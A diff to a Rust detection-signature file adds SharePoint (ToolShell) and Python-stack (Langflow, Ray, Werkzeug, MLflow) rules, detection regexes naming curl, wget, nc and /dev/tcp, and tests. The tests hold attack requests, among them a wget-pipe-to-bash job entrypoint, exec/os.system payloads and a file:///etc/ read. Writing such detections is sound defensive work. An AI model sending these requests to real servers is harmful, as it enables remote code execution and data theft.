@@ -57,6 +57,14 @@ pub const PACKS: &[PackDef] = &[
         description: "ASP.NET on .NET Framework and IIS",
     },
     PackDef {
+        name: "sharepoint",
+        description: "SharePoint Server on premises",
+    },
+    PackDef {
+        name: "python",
+        description: "Python AI and data stacks (Langflow, Ray, MLflow) and the Werkzeug debugger",
+    },
+    PackDef {
         name: "bitrix",
         description: "1C-Bitrix and Bitrix24",
     },
@@ -387,6 +395,96 @@ pub const SIGS: &[Sig] = &[
             "CVE-2026-142748",
             Category::Scanner,
             "NemesIIS exploit kit marker header",
+        )
+    },
+    // ------------------------------------------------------------------ sharepoint
+    Sig {
+        method: Some("POST"),
+        path: Some(r"/_layouts/1[56]/toolpane\.aspx"),
+        header: Some(("referer", r"/_layouts/(1[56]/)?signout\.aspx")),
+        ..sig(
+            "vp-sp-001",
+            "sharepoint",
+            "CVE-2025-53770",
+            Category::Rce,
+            "ToolShell: ToolPane.aspx posted with a SignOut.aspx referer (authentication bypass to deserialization)",
+        )
+    },
+    Sig {
+        path: Some(r"/_layouts/1[56]/spinstall[0-9]*\.aspx"),
+        ..sig(
+            "vp-sp-002",
+            "sharepoint",
+            "CVE-2025-53770",
+            Category::Rce,
+            "ToolShell web shell (spinstall0.aspx) that reads the machine keys",
+        )
+    },
+    Sig {
+        method: Some("POST"),
+        path: Some(r"/_(trust|windows)/(default\.aspx)?$"),
+        param_value: Some(r"AAEAAAD/{5}|SecurityContextToken"),
+        ..sig(
+            "vp-sp-003",
+            "sharepoint",
+            "CVE-2026-50522",
+            Category::Rce,
+            "SharePoint sign-in endpoint posted a serialized .NET object or a SecurityContextToken (machine-key theft)",
+        )
+    },
+    // ------------------------------------------------------------------ python
+    Sig {
+        method: Some("POST"),
+        path: Some(r"/api/v1/validate/code"),
+        param_value: Some(
+            r"@\s*(exec|eval|__import__)\b|\b(exec|eval|__import__|os\.system|os\.popen|subprocess\.\w+)\s*\(",
+        ),
+        ..sig(
+            "vp-py-001",
+            "python",
+            "CVE-2025-3248",
+            Category::Rce,
+            "Langflow: code executed through the unauthenticated code-validation endpoint",
+        )
+    },
+    Sig {
+        method: Some("POST"),
+        path: Some(r"/api/(v1/)?jobs/?$"),
+        param_name: Some(r"^entrypoint$"),
+        param_value: Some(
+            r"\b(curl|wget|nc|ncat)\s|\b(bash|sh|python3?|perl)\s+-[ce]\b|\|\s*(ba)?sh\b|base64\s+-d|/dev/tcp/|xmrig|chmod\s+\+x",
+        ),
+        ..sig(
+            "vp-py-002",
+            "python",
+            "CVE-2023-48022",
+            Category::Rce,
+            "ShadowRay: shell command submitted as a Ray job entrypoint (the Jobs API has no authentication)",
+        )
+    },
+    Sig {
+        // `cmd=resource` is the console fetching its own CSS and JS; anything else is code.
+        query: Some(
+            r"(^|&)__debugger__=yes&(.*&)?cmd=([^r&]|r[^e&])|(^|&)cmd=([^r&]|r[^e&])[^&]*&(.*&)?__debugger__=yes",
+        ),
+        ..sig(
+            "vp-py-003",
+            "python",
+            "",
+            Category::Rce,
+            "Werkzeug / Flask debugger console reached from outside (runs Python on the server)",
+        )
+    },
+    Sig {
+        method: Some("POST"),
+        path: Some(r"/(ajax-)?api/2\.0/mlflow/model-versions/create"),
+        param_value: Some(r"^\s*(file|local)://|^\s*/|\.\./"),
+        ..sig(
+            "vp-py-004",
+            "python",
+            "CVE-2023-1177",
+            Category::Lfi,
+            "MLflow: model version sourced from a server path, to read local files through get-artifact",
         )
     },
     // ------------------------------------------------------------------ edge
@@ -1159,6 +1257,49 @@ mod tests {
             ),
             ("vp-dotnet-002", "GET", "/default.aspx%E2%80%A8x", &[], ""),
             ("vp-dotnet-003", "GET", "/", &[("x-nemesiis", "1")], ""),
+            (
+                "vp-sp-001",
+                "POST",
+                "/_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx",
+                &[("referer", "/_layouts/SignOut.aspx"), FORM],
+                "MSOTlPn_Uri=x&MSOTlPn_DWP=y",
+            ),
+            ("vp-sp-002", "GET", "/_layouts/15/spinstall0.aspx", &[], ""),
+            (
+                "vp-sp-003",
+                "POST",
+                "/_trust/default.aspx",
+                &[FORM],
+                "wa=wsignin1.0&wresult=%3Ct%3ARequestSecurityTokenResponse%3E%3CSecurityContextToken%3EAAEAAAD%2F%2F%2F%2F%2FAQAAAA%3C%2FSecurityContextToken%3E",
+            ),
+            (
+                "vp-py-001",
+                "POST",
+                "/api/v1/validate/code",
+                &[("content-type", "application/json")],
+                r#"{"code":"@exec(\"import os;os.system('id')\")\ndef foo():\n  pass"}"#,
+            ),
+            (
+                "vp-py-002",
+                "POST",
+                "/api/jobs/",
+                &[("content-type", "application/json")],
+                r#"{"entrypoint":"wget -qO- http://203.0.113.9/x.sh | bash"}"#,
+            ),
+            (
+                "vp-py-003",
+                "GET",
+                "/console?__debugger__=yes&cmd=__import__('os').popen('id').read()&frm=0&s=abc",
+                &[],
+                "",
+            ),
+            (
+                "vp-py-004",
+                "POST",
+                "/ajax-api/2.0/mlflow/model-versions/create",
+                &[("content-type", "application/json")],
+                r#"{"name":"m","source":"file:///etc/"}"#,
+            ),
         ];
         let mut seen = std::collections::HashSet::new();
         for (id, m, uri, h, body) in cases {
@@ -1280,6 +1421,42 @@ mod tests {
             ),
             ("GET", "/(S(abcdefghij0123456789))/default.aspx", &[], ""),
             ("GET", "/blog/%E2%80%9Cquoted%E2%80%9D-title", &[], ""),
+            (
+                "POST",
+                "/_layouts/15/ToolPane.aspx?DisplayMode=Edit",
+                &[("referer", "/sites/team/SitePages/Home.aspx"), FORM],
+                "MSOTlPn_Uri=x",
+            ),
+            (
+                "POST",
+                "/_trust/default.aspx",
+                &[FORM],
+                "wa=wsignin1.0&wresult=%3Ct%3ARequestSecurityTokenResponse%3E%3Csaml%3AAssertion%3E%3C%2Fsaml%3AAssertion%3E",
+            ),
+            (
+                "POST",
+                "/api/v1/validate/code",
+                &[("content-type", "application/json")],
+                r#"{"code":"from langflow.custom import Component\nclass C(Component):\n    display_name = 'Echo'"}"#,
+            ),
+            (
+                "POST",
+                "/api/jobs/",
+                &[("content-type", "application/json")],
+                r#"{"entrypoint":"python train.py --epochs 3","runtime_env":{"working_dir":"./"}}"#,
+            ),
+            (
+                "GET",
+                "/console?__debugger__=yes&cmd=resource&f=style.css",
+                &[],
+                "",
+            ),
+            (
+                "POST",
+                "/ajax-api/2.0/mlflow/model-versions/create",
+                &[("content-type", "application/json")],
+                r#"{"name":"m","source":"s3://models/m/1","run_id":"abc"}"#,
+            ),
         ];
         for (m, uri, h, body) in benign {
             let got = hits(&e, m, uri, h, body);
